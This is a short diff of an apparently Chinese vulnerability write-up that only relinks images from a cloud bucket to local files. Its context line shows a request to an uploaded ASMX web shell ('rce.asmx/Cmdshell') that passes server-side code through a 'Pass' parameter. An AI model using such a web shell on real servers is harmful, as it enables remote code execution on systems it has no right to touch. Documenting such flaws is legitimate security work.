@@ -34,10 +34,10 @@ Connection: close
 </soap:Envelope>
 ```
 
-![image-20240702232121891](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407022321942.png)
+![image-20240702232121891](images/C29dR202407022321942.png)
 
 文件路径
 
 `/spool/1/rce.asmx/Cmdshell?Pass=Response.Write("Hello,World")`
 
-![image-20240702232224855](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407022322892.png)
+![image-20240702232224855](images/lMXYH202407022322892.png)
